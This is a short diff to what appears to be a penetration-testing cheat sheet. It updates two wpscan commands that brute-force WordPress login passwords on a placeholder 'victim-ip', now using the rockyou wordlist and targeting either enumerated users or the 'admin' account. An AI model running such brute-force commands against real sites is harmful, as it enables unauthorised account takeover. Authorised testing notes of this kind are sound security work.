@@ -34,10 +34,10 @@
 `wpscan -u http://victim-ip`
 
 -Do wordlist password brute force on enumerated users using 50 threads ...
-wpscan -u http://victim-ip --wordlist darkc0de.lst --threads 50
+`wpscan -u http://victim-ip --wordlist /usr/share/wordlists/rockyou.txt --threads 50`
 
 -Do wordlist password brute force on the 'admin' username only ...
-wpscan -u http://victim-ip--wordlist darkc0de.lst --username admin
+`wpscan -u http://victim-ip--wordlist /usr/share/wordlists/rockyou.txt --username admin`
 
 
 
